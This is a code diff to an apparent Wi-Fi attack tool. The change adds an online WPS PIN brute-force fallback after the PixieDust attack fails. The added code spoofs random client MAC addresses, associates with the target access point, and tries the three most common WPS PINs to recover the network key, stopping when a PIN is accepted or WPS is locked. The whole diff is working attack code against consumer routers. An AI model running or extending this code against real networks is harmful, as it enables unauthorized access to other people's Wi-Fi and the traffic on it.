@@ -1774,6 +1774,8 @@ async def _auto_pin_to_psk(
         ui.info(f"Target: {ap.ssid} ({ap.bssid})  ch {ap.channel}")
 
     resolved_modes = list(modes) if modes else wpscrack.resolve_modes(None, deep=deep)
+    if "rtl819x" in resolved_modes:
+        resolver_timeout = max(resolver_timeout, 120.0)
     bssid = str_to_mac(ap.bssid)
     wps_log = _wps_log(ui)
     notes: list[str] = []
@@ -1951,6 +1953,69 @@ async def _auto_pin_to_psk(
         flow="same_session",
         assoc_count=assoc_count,
     )
+
+    # Common-PIN fallback: wifit3's WPS campaign tries the canonical PINs
+    # online when PixieDust yields nothing. Keep it bounded to the top three.
+    if (pin is None and outcome is not None
+            and verify_res.status_code == "pin_not_found_in_session"):
+        try:
+            from wifit3.campaigns.wps.pins import COMMON_PINS
+            from wifit3.campaigns.wps.registrar import PinResult
+            candidates = list(COMMON_PINS[:3])
+            if ui and candidates:
+                ui.info("No PixieDust PIN; trying the common WPS PINs online…")
+            for idx, cand in enumerate(candidates):
+                if ui:
+                    ui.info(f"Trying common PIN {idx + 1}/{len(candidates)}…")
+                mac2 = random_client_mac()
+                await iface.set_channel(ap.channel)
+                await iface.enable_rx_acks()
+                assumed2 = await iface.set_fake_mac(mac_to_str(mac2), bssid)
+                if assumed2:
+                    mac2 = str_to_mac(assumed2)
+                assoc2 = Association(
+                    iface, ap.bssid, ap.ssid, ap.channel, our_mac=mac2,
+                    assoc_trailer_ies=wps_assoc_ie(WPS_REQ_REGISTRAR, ap.wsc_2_0),
+                )
+                transport2 = WlanTransport(iface, bssid, mac2)
+                assoc2.start()
+                transport2.start()
+                assoc_count += 1
+                outcome2 = None
+                try:
+                    if not await assoc2.associate():
+                        if ui:
+                            ui.warn(f"association refused for common PIN {idx + 1}/{len(candidates)}")
+                        continue
+                    reg2 = WpsRegistrar(
+                        transport2, bssid, mac2, ap.channel, ap.wsc_2_0,
+                        msg_timeout=3.0,
+                        eapol_start_timeout=eapol_interval,
+                        overall_timeout=14.0,
+                        max_resends=2,
+                        eapol_max_resends=3,
+                        tx_ack=True,
+                        ack_resends=1,
+                        is_associated=lambda: assoc2.associated,
+                        log=wps_log,
+                    )
+                    outcome2 = await reg2.try_pin(pin=cand)
+                finally:
+                    await _cleanup_wlan_session(iface, transport2, assoc2, bssid, mac2)
+                if outcome2 is not None and outcome2.result is PinResult.SUCCESS:
+                    pin = cand
+                    verify_res = _outcome_to_verify_result(
+                        outcome2, cand, ap.ssid, flow="common_pin", assoc_count=assoc_count)
+                    if ui:
+                        ui.ok(f"WPS PIN accepted: {cand}")
+                    break
+                if outcome2 is not None and outcome2.config_error == 15:
+                    if ui:
+                        ui.warn("AP reports WPS locked; stopping common PIN attempts")
+                    break
+        except Exception as exc:
+            if ui:
+                ui.warn(f"common PIN fallback skipped: {exc}")
 
     # Flow B fallback: ONLY if AP dropped the captured session before M4 was ever sent,
     # never after pin_not_found_in_session / rejected / locked / M7 completion.
